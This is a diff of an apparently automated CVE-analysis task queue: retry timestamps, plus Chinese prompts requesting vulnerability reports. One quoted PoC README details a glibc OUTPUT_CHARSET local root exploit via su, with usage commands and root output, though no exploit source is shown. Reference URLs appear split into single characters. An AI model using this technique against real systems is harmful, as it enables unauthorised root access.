@@ -10,7 +10,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798271996.6295142,
     "last_attempt": 1798296355.4153764,
-    "next_attempt": 1798670166.981866,
+    "next_attempt": 1798687005.254657,
     "metadata": {},
     "task_id": "task_CVE-2026-118028_1798271996",
     "required_result_fields": [
@@ -39,7 +39,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798272018.9207737,
     "last_attempt": 1798342452.0854743,
-    "next_attempt": 1798670160.4154775,
+    "next_attempt": 1798687003.5159128,
     "metadata": {},
     "task_id": "task_CVE-2026-43499_1798272018",
     "required_result_fields": [
@@ -68,7 +68,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798296357.512101,
     "last_attempt": 1798342447.0832546,
-    "next_attempt": 1798670155.7875602,
+    "next_attempt": 1798687014.4021108,
     "metadata": {},
     "task_id": "task_CVE-2026-98260_1798296357",
     "required_result_fields": [
@@ -97,7 +97,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798296363.3024087,
     "last_attempt": 1798592518.3793132,
-    "next_attempt": 1798670202.241046,
+    "next_attempt": 1798687054.4736865,
     "metadata": {},
     "task_id": "task_CVE-2026-15459_1798296363",
     "required_result_fields": [
@@ -126,7 +126,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798312443.172574,
     "last_attempt": 1798572363.3172898,
-    "next_attempt": 1798670199.2407496,
+    "next_attempt": 1798687035.384062,
     "metadata": {},
     "task_id": "task_CVE-2026-142748_1798312443",
     "required_result_fields": [
@@ -155,7 +155,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798312454.1995497,
     "last_attempt": 1798391535.85008,
-    "next_attempt": 1798670164.493727,
+    "next_attempt": 1798687015.7345972,
     "metadata": {},
     "task_id": "task_CVE-2026-46333_1798312454",
     "required_result_fields": [
@@ -184,7 +184,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798342437.075584,
     "last_attempt": 1798572363.3181634,
-    "next_attempt": 1798670197.4448886,
+    "next_attempt": 1798687054.5119028,
     "metadata": {},
     "task_id": "task_CVE-2026-115547_1798342437",
     "required_result_fields": [
@@ -213,7 +213,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798391525.8427112,
     "last_attempt": 1798448619.317312,
-    "next_attempt": 1798670168.8265402,
+    "next_attempt": 1798687004.7751532,
     "metadata": {},
     "task_id": "task_CVE-2026-160567_1798391525",
     "required_result_fields": [
@@ -242,7 +242,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798391538.53975,
     "last_attempt": 1798572368.3328445,
-    "next_attempt": 1798670194.8917258,
+    "next_attempt": 1798687041.3490818,
     "metadata": {},
     "task_id": "task_CVE-2025-48757_1798391538",
     "required_result_fields": [
@@ -271,7 +271,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798407772.0457056,
     "last_attempt": 1798572363.32341,
-    "next_attempt": 1798670204.4851513,
+    "next_attempt": 1798687060.3739774,
     "metadata": {},
     "task_id": "task_CVE-2026-99235_1798407772",
     "required_result_fields": [
@@ -300,7 +300,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798422655.2700791,
     "last_attempt": 1798514420.3998446,
-    "next_attempt": 1798670155.2904377,
+    "next_attempt": 1798687007.4322946,
     "metadata": {},
     "task_id": "task_CVE-2026-127584_1798422655",
     "required_result_fields": [
@@ -329,7 +329,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798448605.9779546,
     "last_attempt": 1798592518.3809366,
-    "next_attempt": 1798670207.8823085,
+    "next_attempt": 1798687051.6232157,
     "metadata": {},
     "task_id": "task_CVE-2026-160591_1798448605",
     "required_result_fields": [
@@ -358,7 +358,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798448619.3148086,
     "last_attempt": 1798545124.9301145,
-    "next_attempt": 1798670155.0173302,
+    "next_attempt": 1798687004.2420235,
     "metadata": {},
     "task_id": "task_CVE-2026-89746_1798448619",
     "required_result_fields": [
@@ -387,7 +387,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798489746.2216866,
     "last_attempt": 1798572368.3338256,
-    "next_attempt": 1798670212.211448,
+    "next_attempt": 1798687056.508351,
     "metadata": {},
     "task_id": "task_CVE-2026-160967_1798489746",
     "required_result_fields": [
@@ -416,7 +416,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798514405.719713,
     "last_attempt": 1798572348.9815934,
-    "next_attempt": 1798670160.5892987,
+    "next_attempt": 1798687004.6512408,
     "metadata": {},
     "task_id": "task_CVE-2026-99491_1798514405",
     "required_result_fields": [
@@ -445,7 +445,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798514410.3603573,
     "last_attempt": 1798592518.3877947,
-    "next_attempt": 1798670210.8518689,
+    "next_attempt": 1798687053.7252998,
     "metadata": {},
     "task_id": "task_CVE-2026-75650_1798514410",
     "required_result_fields": [
@@ -474,7 +474,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798545114.8737175,
     "last_attempt": 1798572368.3392174,
-    "next_attempt": 1798670162.2910588,
+    "next_attempt": 1798687009.7531035,
     "metadata": {},
     "task_id": "task_CVE-2026-111182_1798545114",
     "required_result_fields": [
@@ -503,7 +503,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798545128.5129292,
     "last_attempt": 1798572368.3392947,
-    "next_attempt": 1798670154.5414042,
+    "next_attempt": 1798687003.656422,
     "metadata": {},
     "task_id": "task_CVE-2026-25302_1798545128",
     "required_result_fields": [
@@ -532,7 +532,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798572338.968043,
     "last_attempt": 1798592503.3745425,
-    "next_attempt": 1798670166.2728176,
+    "next_attempt": 1798687016.356186,
     "metadata": {},
     "task_id": "task_CVE-2026-143204_1798572338",
     "required_result_fields": [
@@ -561,7 +561,7 @@
     "last_error": "API返回空结果",
     "created_at": 1798572353.3127608,
     "last_attempt": 1798592518.3891437,
-    "next_attempt": 1798670164.0053875,
+    "next_attempt": 1798687013.156907,
     "metadata": {},
     "task_id": "task_CVE-2026-120028_1798572353",
     "required_result_fields": [
@@ -582,15 +582,15 @@
   {
     "cve_id": "CVE-2026-157840",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-157840\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"In the Linux kernel, the following vulnerability has been resolved:\\n\\nipv4: ignore ICMP errors for IPv6 sockets that never send IPv4\\n\\ntcp_v4_err() and udp_err() look up the socket that sent the quoted\\npacket by its IPv4 address fields, and can find an IPv6 socket that\\nnever sends IPv4. Such a socket holds the LOOPBACK4_IPV6 placeholder\\n(127.0.0.6) in those fields, which a remote sender can write in the\\nquoted header, and a UDP socket bound to :: is found by port alone.\\n\\nThe IPv4 handler then acts on the IPv6 socket. A Fragmentation Needed\\ncaches an IPv4 route in it, which the next IPv6 transmit reads as an\\nrt6_info, 32 bytes past the end of the rtable:\\n\\n  BUG: KASAN: slab-out-of-bounds in ip6_xmit+0x141/0x1020\\n  Read of size 8 at addr ff110000110c19d0 by task v4mapped_rtable/239\\n\\nA destination unreachable aborts a pending IPv6 handshake, and\\nipv4_sk_update_pmtu() reads a cached rt6_info as an rtable.\\n\\nThis is remotely reachable in at least three ways. A TCP child that\\ncookie_v6_check() creates from an ACK with a v4-mapped source address is\\nhashed by the placeholder (2^29 guesses for the cookie). An ordinary IPv6\\nconnection is found the same way if its hash equals the hash of the\\nplaceholder tuple (2^32 attempts, as long as nothing leaks the keys).\\nThe third way is an L2TP tunnel socket over UDP/IPv6 bound to ::, which\\nis found by port alone.\\n\\nFix this where the handlers act on the socket:\\n- tcp_v4_err() ignores the error if the socket sends IPv6: its\\n  icsk_af_ops build an IPv6 header, or it is a request made from an\\n  IPv6 SYN. The address alone is not enough, as an IPv6 connection can\\n  have a v4-mapped local address.\\n- udp_err() and __udp4_lib_err_encap() ignore an IPv6 socket whose\\n  local address is neither :: nor v4-mapped, and ipv4_sk_update_pmtu()\\n  leaves a cached route of another family alone. The latter covers an\\n  unconnected kernel L2TP socket bound to ::, which sends IPv6.\\n\\nAlso, make mptcpv6_handle_mapped() and mptcp_subflow_tcp_fallback() use\\nWRITE_ONCE() so this can't introduce a data race with tcp_v4_err(),\\nwhich now reads icsk_af_ops even while the user owns the socket.\\n\\nTested on v7.4-rc7 and on stable 7.3, 6.18, 6.12, 6.6 and 6.1 with KASAN.\\nWithout the patch, a forged ICMPv4 error triggers the report above\\nthrough each of the three routes; with it, none do. v4-mapped sockets\\nand dual-stack sockets that send IPv4 still get their ICMP errors.\\n\\nI found the second and third remote routes during an LLM-based variant\\nanalysis of netdev patches that had KASAN reports. Hyunwoo Kim found the\\nfirst route.\", \"\\u6807\\u9898: Linux \\u5185\\u6838 ICMPv4 \\u9519\\u8bef\\u5904\\u7406\\u7c7b\\u578b\\u6df7\\u6dc6\\u8fdc\\u7a0b\\u5185\\u5b58\\u7834\\u574f\\u6f0f\\u6d1e\"], \"published_date\": \"2026-12-29T12:19:22.647\", \"last_modified_date\": \"2026-12-30T14:20:55.443\", \"cvss_score\": 9.8, \"severity\": \"CRITICAL\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"1\", \"0\", \"d\", \"1\", \"0\", \"6\", \"6\", \"a\", \"a\", \"6\", \"7\", \"c\", \"8\", \"5\", \"6\", \"8\", \"1\", \"6\", \"5\", \"8\", \"1\", \"a\", \"4\", \"c\", \"4\", \"7\", \"4\", \"d\", \"c\", \"5\", \"7\", \"d\", \"b\", \"0\", \"9\", \"2\", \"0\", \"7\", \"8\", \"e\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"3\", \"6\", \"3\", \"3\", \"2\", \"9\", \"e\", \"e\", \"9\", \"9\", \"3\", \"6\", \"c\", \"0\", \"4\", \"1\", \"8\", \"1\", \"a\", \"1\", \"b\", \"1\", \"4\", \"4\", \"2\", \"1\", \"9\", \"3\", \"3\", \"6\", \"5\", \"d\", \"a\", \"f\", \"2\", \"7\", \"3\", \"9\", \"7\", \"b\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"3\", \"d\", \"e\", \"f\", \"4\", \"b\", \"9\", \"5\", \"f\", \"c\", \"3\", \"d\", \"6\", \"f\", \"4\", \"8\", \"4\", \"1\", \"4\", \"7\", \"f\", \"2\", \"1\", \"5\", \"b\", \"5\", \"d\", \"c\", \"8\", \"f\", \"e\", \"3\", \"c\", \"1\", \"3\", \"6\", \"e\", \"5\", \"9\", \"e\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"5\", \"c\", \"b\", \"a\", \"3\", \"d\", \"0\", \"c\", \"7\", \"9\", \"3\", \"2\", \"6\", \"6\", \"8\", \"c\", \"d\", \"3\", \"2\", \"2\", \"1\", \"2\", \"8\", \"4\", \"4\", \"f\", \"7\", \"1\", \"4\", \"1\", \"6\", \"7\", \"2\", \"c\", \"7\", \"3\", \"5\", \"b\", \"6\", \"5\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"6\", \"c\", \"2\", \"3\", \"6\", \"0\", \"1\", \"a\", \"4\", \"d\", \"4\", \"8\", \"0\", \"2\", \"9\", \"c\", \"7\", \"1\", \"9\", \"3\", \"d\", \"2\", \"7\", \"2\", \"7\", \"b\", \"e\", \"3\", \"3\", \"9\", \"5\", \"c\", \"d\", \"b\", \"7\", \"0\", \"4\", \"c\", \"d\", \"1\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"g\", \"i\", \"t\", \".\", \"k\", \"e\", \"r\", \"n\", \"e\", \"l\", \".\", \"o\", \"r\", \"g\", \"/\", \"s\", \"t\", \"a\", \"b\", \"l\", \"e\", \"/\", \"c\", \"/\", \"e\", \"f\", \"4\", \"4\", \"6\", \"b\", \"3\", \"d\", \"0\", \"f\", \"9\", \"b\", \"7\", \"7\", \"e\", \"c\", \"f\", \"a\", \"b\", \"2\", \"f\", \"3\", \"1\", \"0\", \"d\", \"9\", \"b\", \"f\", \"5\", \"9\", \"b\", \"e\", \"d\", \"2\", \"d\", \"1\", \"5\", \"3\", \"4\", \"f\", \"h\", \"t\", \"t\", \"p\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"o\", \"p\", \"e\", \"n\", \"w\", \"a\", \"l\", \"l\", \".\", \"c\", \"o\", \"m\", \"/\", \"l\", \"i\", \"s\", \"t\", \"s\", \"/\", \"o\", \"s\", \"s\", \"-\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"2\", \"0\", \"2\", \"6\", \"/\", \"1\", \"2\", \"/\", \"2\", \"9\", \"/\", \"1\", \"1\", \"h\", \"t\", \"t\", \"p\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"o\", \"p\", \"e\", \"n\", \"w\", \"a\", \"l\", \"l\", \".\", \"c\", \"o\", \"m\", \"/\", \"l\", \"i\", \"s\", \"t\", \"s\", \"/\", \"o\", \"s\", \"s\", \"-\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"2\", \"0\", \"2\", \"6\", \"/\", \"1\", \"2\", \"/\", \"2\", \"9\", \"/\", \"9\", \"h\", \"t\", \"t\", \"p\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"o\", \"p\", \"e\", \"n\", \"w\", \"a\", \"l\", \"l\", \".\", \"c\", \"o\", \"m\", \"/\", \"l\", \"i\", \"s\", \"t\", \"s\", \"/\", \"o\", \"s\", \"s\", \"-\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"2\", \"0\", \"2\", \"6\", \"/\", \"1\", \"2\", \"/\", \"3\", \"0\", \"/\", \"5\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"g\", \"u\", \"s\", \".\", \"r\", \"e\", \"d\", \"/\", \"C\", \"o\", \"n\", \"f\", \"u\", \"s\", \"e\", \"d\", \"T\", \"C\", \"P\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"n\", \"e\", \"w\", \"s\", \".\", \"y\", \"c\", \"o\", \"m\", \"b\", \"i\", \"n\", \"a\", \"t\", \"o\", \"r\", \".\", \"c\", \"o\", \"m\", \"/\", \"i\", \"t\", \"e\", \"m\", \"?\", \"i\", \"d\", \"=\", \"5\", \"1\", \"1\", \"0\", \"9\", \"3\", \"0\", \"4\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] GitHub - 0xMarcio/pocindex: Search public CVE proof-of-concept exploits ...\n [description] PoC Index: Search public CVE proof-of-concept exploits from GitHub, Nuclei, ExploitDB, Metasploit and Vulhub, with CVSS, EPSS and CISA KEV context. Find exploits by CVE, vendor, product or keyword.\n [link] https://github.com/0xMarcio/pocindex\n [webpage 0 end]\n[webpage 1 begin] [title] CVE-2026-157840 - Red Hat Customer Portal\n [description] Statement An impact rating of Important has been assigned for this vulnerability because an unauthenticated remote attacker can trigger an out-of-bounds memory read in the Linux kernel network stack, resulting in an immediate system crash and denial of service without requiring prior authentication or local user interaction.\n [link] https://access.redhat.com/security/cve/cve-2026-157840\n [webpage 1 end]\n[webpage 2 begin] [title] CVE-2026-157840 - vulnerability database | Vulners.com\n [description] A remotely exploitable slab-out-of-bounds vulnerability exists in the Linux kernel IPv4 error-handling paths (tcp_v4_err () and udp_err ()). These handlers can match an IPv6 socket via the LOOPBACK4_IPV6 placeholder address (127.0.0.6), then act on it as an IPv4 socket—causing the kernel to misinterpret an rt6_info as an rtable, reading 32 bytes past the allocation boundary. A remote ...\n [link] https://vulners.com/cve/CVE-2026-157840\n [webpage 2 end]\n[webpage 3 begin] [title] ConfusedTCP (CVE-2026-157840): Check, Mitigate, Patch Linux\n [description] CVE-2026-157840 (ConfusedTCP) lets a remote attacker corrupt Linux kernel memory. Check your kernel, drop the forged ICMP with iptables or nftables, patch.\n [link] https://computingforgeeks.com/linux-kernel-cve-2026-157840/\n [webpage 3 end]\n[webpage 4 begin] [title] GitHub - JDWILSON80/cve-2026-pocs: A community-curated, verified ...\n [description] A community-curated, verified collection of Proof-of-Concept exploits for CVEs disclosed in 2026. - JDWILSON80/cve-2026-pocs\n [link] https://github.com/JDWILSON80/cve-2026-pocs\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/24487c7805d84a7fecf1a12b9b13d364/README.md\n---\n# Paranoid-ConfusedTCP-CVE-2026-157840\nThis rule drops incoming ICMPv4 Destination Unreachable messages that arrive outside loopback and quote an IPv4 packet with 127.0.0.6 as its source. Ordinary ping requests and unrelated ICMP errors remain subject to your existing firewall policy.\n\n\n---\n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
-    "retry_count": 2,
+    "retry_count": 3,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
     "error_type": "client_error",
     "last_error": "API返回空结果",
     "created_at": 1798648959.675686,
-    "last_attempt": 1798670132.151648,
-    "next_attempt": 1798670153.8719668,
+    "last_attempt": 1798686988.7585177,
+    "next_attempt": 1798687032.0075984,
     "metadata": {},
     "task_id": "task_CVE-2026-157840_1798648959",
     "required_result_fields": [
@@ -611,15 +611,15 @@
   {
     "cve_id": "CVE-2026-136270",
     "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-136270\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"The OUTPUT_CHARSET environment variable is not sanitized and is passed to AT_SECURE programs in the GNU C Library versions from 2.2 to 2.44, which may allow an attacker to pass a crafted value for the environment variable, resulting in a privilege escalation.\\n\\nThe attacker must have access to influence the environment on the target system to exploit this, and must also have access to execute standard setuid programs on that system.\", \"\\u6807\\u9898: linux glibc \\u672c\\u5730\\u63d0\\u6743\\u6f0f\\u6d1e\\u3010POC\\u66f4\\u65b0\\u3011\"], \"published_date\": \"2026-12-08T18:22:36.737\", \"last_modified_date\": \"2026-12-30T01:18:05.157\", \"cvss_score\": 7.8, \"severity\": \"HIGH\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"s\", \"o\", \"u\", \"r\", \"c\", \"e\", \"w\", \"a\", \"r\", \"e\", \".\", \"o\", \"r\", \"g\", \"/\", \"g\", \"i\", \"t\", \"/\", \"?\", \"p\", \"=\", \"g\", \"l\", \"i\", \"b\", \"c\", \".\", \"g\", \"i\", \"t\", \";\", \"a\", \"=\", \"b\", \"l\", \"o\", \"b\", \"_\", \"p\", \"l\", \"a\", \"i\", \"n\", \";\", \"f\", \"=\", \"a\", \"d\", \"v\", \"i\", \"s\", \"o\", \"r\", \"i\", \"e\", \"s\", \"/\", \"G\", \"L\", \"I\", \"B\", \"C\", \"-\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \"-\", \"0\", \"0\", \"3\", \"3\", \";\", \"h\", \"b\", \"=\", \"H\", \"E\", \"A\", \"D\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"s\", \"o\", \"u\", \"r\", \"c\", \"e\", \"w\", \"a\", \"r\", \"e\", \".\", \"o\", \"r\", \"g\", \"/\", \"g\", \"i\", \"t\", \"/\", \"?\", \"p\", \"=\", \"g\", \"l\", \"i\", \"b\", \"c\", \".\", \"g\", \"i\", \"t\", \";\", \"a\", \"=\", \"c\", \"o\", \"m\", \"m\", \"i\", \"t\", \"d\", \"i\", \"f\", \"f\", \";\", \"h\", \"=\", \"3\", \"6\", \"0\", \"5\", \"9\", \"0\", \"d\", \"3\", \"b\", \"2\", \"3\", \"3\", \"9\", \"f\", \"1\", \"4\", \"1\", \"8\", \"e\", \"8\", \"2\", \"8\", \"0\", \"6\", \"c\", \"3\", \"3\", \"4\", \"a\", \"3\", \"d\", \"f\", \"f\", \"c\", \"7\", \"3\", \"1\", \"3\", \"e\", \"7\", \"h\", \"t\", \"t\", \"p\", \":\", \"/\", \"/\", \"w\", \"w\", \"w\", \".\", \"o\", \"p\", \"e\", \"n\", \"w\", \"a\", \"l\", \"l\", \".\", \"c\", \"o\", \"m\", \"/\", \"l\", \"i\", \"s\", \"t\", \"s\", \"/\", \"o\", \"s\", \"s\", \"-\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"2\", \"0\", \"2\", \"6\", \"/\", \"1\", \"2\", \"/\", \"2\", \"9\", \"/\", \"1\", \"2\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/95a06edc336905d57472945c2d83136e/README.md\n---\n# CVE-2026-136270 PoC\n\nProof-of-concept for **CVE-2026-136270**, a glibc privilege-escalation\nvulnerability in `OUTPUT_CHARSET` / gettext handling that affects setuid\nprograms such as `su`.\n\n> **Supported platform:** Debian 12 (bookworm), x86_64, with the exact\n> vulnerable package builds listed below. At present the exploit is calibrated\n> **only for Debian**; it does not support Ubuntu, RHEL, Fedora, Arch, or other\n> builds. Use it only in a disposable VM or container that you own.\n\n## Affected versions and status\n\nThe vulnerability is present in glibc builds that accept an attacker-controlled\n`OUTPUT_CHARSET` in secure (setuid) execution before the fix.\n\nThis PoC was validated against:\n\n| Component | Version |\n|---|---|\n| Distribution | Debian 12 (bookworm), x86_64 |\n| glibc | `2.36-9+deb12u14` |\n| util-linux (`/usr/bin/su`) | `2.38.1-5+deb12u4` |\n| `/usr/bin/su` mode | setuid root (`-rwsr-xr-x`) |\n\nPatched builds such as Debian `2.36-9+deb12u15` or later and Ubuntu\n`2.39-0ubuntu8.13` or later are **not vulnerable**.\n\n## Technical details\n\nCVE-2026-136270 is a privilege-escalation issue in glibc's gettext message\ncharacter-set conversion.\n\nIn a setuid process, glibc is supposed to ignore untrusted environment\nvariables. Sensitive variables are looked up with `__libc_secure_getenv` and\nincluded in `unsecvars.h`, which lists variables removed or ignored for\n`AT_SECURE` execution. However, `get_output_charset()` in\n`intl/dcigettext.c` used plain `getenv(\"OUTPUT_CHARSET\")`, and\n`OUTPUT_CHARSET` was missing from `unsecvars.h`. A local user could therefore\nselect the output character set that glibc uses when converting translated\nmessages in a setuid program.\n\nThe bug becomes exploitable because of how the conversion handles the\nterminating NUL byte. When glibc converts a translated message to a stateful\ncharset such as UTF-7, the NUL terminator is not emitted as a literal `0x00`\nbyte; UTF-7 encodes it as base64 (for example, as `+AA`). The converted buffer\nis therefore not NUL-terminated at the expected boundary, and glibc continues\nreading into adjacent attacker-controlled memory — the environment value that\nsupplied `OUTPUT_CHARSET`.\n\n`util-linux`'s `su` uses gettext for its diagnostics. With a German message\ncatalogue (`LANGUAGE=de`) and `LC_ALL=C.UTF-8`, the translated error message\nfor an invalid option (`su -Z`) is converted using the attacker-selected\n`OUTPUT_CHARSET`. The resulting error string contains attacker-controlled\nformat directives, and `su` passes this translated string to `fprintf` as a\nformat string. `%n` conversions turn the format-string bug into limited writes\nthat let the PoC redirect execution to an attacker-supplied program with root\nprivileges.\n\n### Fix\n\nglibc fixed the issue in commit `360590d3b2` (8 December 2026) by using\n`__libc_secure_getenv` for `OUTPUT_CHARSET` and adding the variable to\n`unsecvars.h`. The relevant change is:\n\n```c\n- const char *value = getenv (\"OUTPUT_CHARSET\");\n+ const char *value = __libc_secure_getenv (\"OUTPUT_CHARSET\");\n```\n\n## How the PoC works\n\n1. `exploit.py` checks that the local libc, `/usr/bin/su`, German translation,\n   and UTF-7 conversion match the supported Debian 12 build.\n2. It compiles `pwn.c` into `/tmp/glibchit_pwn`.\n3. It runs `/usr/bin/su -Z` as an unprivileged user with `OUTPUT_CHARSET` set\n   to a crafted UTF-7 value. Because both `su` and libc are PIE binaries, the\n   script retries with multiple worker processes until the randomized address\n   layout matches the required values.\n4. On success, the overwritten control flow executes `/tmp/glibchit_pwn` with\n   root privileges. The default payload runs `id > /tmp/pwned 2>&1` and exits.\n5. The script prints the contents of `/tmp/pwned` and reports `SUCCESS`.\n\n## Usage\n\nRun as an **unprivileged user**, not as root. The point of the PoC is to show\nthat an ordinary user can obtain root through setuid `/usr/bin/su`.\n\n```bash\nchmod +x exploit.py\npython3 exploit.py\n```\n\nArguments:\n\n```text\npython3 exploit.py [workers] [timeout_seconds]\n```\n\nDefaults: `8` workers and `60` seconds. For example:\n\n```bash\npython3 exploit.py 8 120\n```\n\n### Requirements\n\n- Debian 12 x86_64 with the vulnerable package versions listed above.\n- German translations for `util-linux` and glibc (`libc-l10n`,\n  `util-linux-locales`).\n- UTF-7 gconv module (normally provided by `libc-bin`).\n- `python3` and `gcc`.\n- ASLR enabled (`/proc/sys/kernel/randomize_va_space` must not be `0`).\n- Write access to `/tmp`.\n\nIf `/tmp/pwned` already exists and is owned by root from an earlier run,\nremove it as root before running the script:\n\n```bash\nrm -f /tmp/pwned /tmp/glibchit_pwn\n```\n\n### Example output\n\n```text\nASLR randomize_va_space = 2\ncompiled payload: /tmp/glibchit_pwn from /work/pwn.c\npreflight OK: libc/su offsets, German translation, UTF-7, and stack layout verified\nRESULT SUCCESS attempts 12015 time 6.43 rate 1867.7\nuid=0(root) gid=0(root) groups=0(root),1000(pwn)\n```\n\nTiming \n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 